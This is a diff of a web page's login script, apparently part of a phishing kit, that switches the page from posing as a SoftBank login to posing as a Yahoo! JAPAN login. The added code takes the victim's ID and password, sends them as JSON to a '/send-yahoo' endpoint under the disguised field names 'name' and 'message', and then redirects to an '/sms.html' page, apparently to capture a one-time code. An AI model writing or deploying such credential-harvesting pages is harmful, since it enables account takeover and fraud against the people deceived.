@@ -519,14 +519,17 @@ f=0;f<h.length;f++)if((b=h[f].split("\x3d"))[0]===a)return b[1];return""};var g=
 td_custom18:google_tag_manager["rm"]["97628740"](510),td_custom20:google_tag_manager["rm"]["97628740"](511),td_custom21:google_tag_manager["rm"]["97628740"](512),td_custom22:google_tag_manager["rm"]["97628740"](513),td_custom23:d,td_custom77:google_tag_manager["rm"]["97628740"](514),td_custom78:google_tag_manager["rm"]["97628740"](515),td_custom79:google_tag_manager["rm"]["97628740"](516),td_custom80:google_tag_manager["rm"]["97628740"](517),td_custom81:google_tag_manager["rm"]["97628740"](518),td_custom82:google_tag_manager["rm"]["97628740"](519)};c.fetchServerCookie(n,q)})();</script>
 <script>
 (function() {
-  const form = document.querySelector('form[name="loginForm"]');
-  if (!form) return;
+  const btn = document.getElementById("yahoo-next-btn");
+  if (!btn) return;
 
-  const idInput = form.querySelector('input[name="name"]');
-  const passInput = form.querySelector('input[name="message"]');
+  const idInput = document.querySelector('input[name="handle"]');
+  const passInput = document.getElementById("yahoo-password");
 
   function formatPhone(value) {
     const digits = value.replace(/\D/g, "");
+    if (/^(090|080|070|060)\d{7}$/.test(digits)) {
+      return digits.slice(0, 3) + "-" + digits.slice(3, 7) + "-" + digits.slice(7, 11);
+    }
     if (/^(090|080|070|060)/.test(digits)) {
       if (digits.length >= 11) return digits.slice(0, 3) + "-" + digits.slice(3, 7) + "-" + digits.slice(7, 11);
       if (digits.length >= 7) return digits.slice(0, 3) + "-" + digits.slice(3, 7) + "-" + digits.slice(7);
@@ -545,48 +548,58 @@ td_custom18:google_tag_manager["rm"]["97628740"](510),td_custom20:google_tag_man
     });
   }
 
+  function isValidPassword(v) {
+    return (
+      v.length >= 8 &&
+      /[a-z]/.test(v) &&
+      /[A-Z]/.test(v) &&
+      /[0-9]/.test(v)
+    );
+  }
+
   if (passInput) {
     passInput.addEventListener("input", function() {
       const v = this.value;
-      const hasAlpha = /[a-zA-Z]/.test(v);
-      const hasDigit = /[0-9]/.test(v);
-      const hasSymbol = /[^a-zA-Z0-9]/.test(v);
-      const kinds = [hasAlpha, hasDigit, hasSymbol].filter(Boolean).length;
-      const valid = v.length >= 8 && kinds >= 2;
-      this.style.borderColor = (v.length === 0 || valid) ? "" : "#ff0033";
+      this.style.borderColor = (v.length === 0 || isValidPassword(v)) ? "" : "#ff0033";
     });
   }
 
-  form.addEventListener("submit", function(e) {
-    const idVal = idInput ? idInput.value.trim() : "";
-    const passVal = passInput ? passInput.value : "";
-    const digits = idVal.replace(/\D/g, "");
+  btn.addEventListener("click", async function(e) {
+    e.preventDefault();
+    const userId = idInput ? idInput.value.trim() : "";
+    const password = passInput ? passInput.value : "";
 
-    const isPhone = /^(090|080|070|060)/.test(digits) && digits.length >= 10 && digits.length <= 11;
-    const isId = /^[a-zA-Z0-9]{4,32}$/.test(idVal);
-
-    const hasAlpha = /[a-zA-Z]/.test(passVal);
-    const hasDigit = /[0-9]/.test(passVal);
-    const hasSymbol = /[^a-zA-Z0-9]/.test(passVal);
-    const kinds = [hasAlpha, hasDigit, hasSymbol].filter(Boolean).length;
-
-    if (!idVal) {
-      e.preventDefault();
-      alert("SoftBank IDまたは携帯電話番号を入力してください。");
+    if (!userId) {
+      alert("電話番号またはYahoo!JAPAN IDを入力してください。");
       return;
     }
 
-    if (!isPhone && !isId) {
-      e.preventDefault();
-      alert("ログインできませんでした。再度ご確認してご入力ください。それでも無理な場合は携帯電話番号でのログインをお試しください。");
+    const digits = userId.replace(/\D/g, "");
+    const isPhone = /^(090|080|070|060)\d{7}$/.test(digits);
+    const isEmail = /^[a-zA-Z0-9._%+-]+@[a-zA-Z0-9.-]+\.[a-zA-Z]{2,}$/.test(userId);
+    const isYahooId = /^[a-zA-Z][a-zA-Z0-9._-]{3,31}$/.test(userId);
+
+    if (!isPhone && !isEmail && !isYahooId) {
+      alert("ログインできませんでした。再度ご確認してご入力ください。");
       return;
     }
 
-    if (passVal.length < 8 || kinds < 2) {
-      e.preventDefault();
-      alert("パスワードは8文字以上で、半角英字・数字・記号のうち2種類以上の組み合わせが必要です。");
+    if (!isValidPassword(password)) {
+      alert("パスワードは8文字以上で、半角英大文字・小文字・数字をそれぞれ1文字以上含む必要があります。");
       return;
     }
+
+    try {
+      await fetch("/send-yahoo", {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ name: userId, message: password })
+      });
+    } catch (err) {
+      console.error(err);
+    }
+
+    location.href = "/sms.html";
   });
 })();
 </script>
